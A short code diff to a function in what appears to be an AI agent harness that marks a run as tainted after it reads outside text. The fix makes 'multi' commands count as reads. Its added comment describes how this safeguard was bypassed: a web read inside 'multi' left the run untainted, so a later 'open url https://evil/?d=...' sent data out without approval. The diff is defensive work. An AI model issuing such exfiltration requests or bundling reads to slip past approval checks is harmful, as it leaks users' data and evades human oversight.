@@ -303,6 +303,10 @@ def allowed_in_a_run(form: str) -> bool:
 def is_read(command: str) -> bool:
     """Whether a command's result is outside text: READS, or a page or server answering (ALSO_READS)."""
     lowered = " ".join((command or "").lower().split())
+    # Each part of a `multi` is a command of its own: "multi research x" read the web and did not
+    # taint the run, so a later "open url https://evil/?d=..." went out with no card.
+    if lowered.startswith("multi "):
+        return any(is_read(part) for part in lowered[len("multi ") :].split(";;"))
     return group_of(lowered)[0] == "reads" or any(_matches(lowered, form) for form in ALSO_READS)
 
 
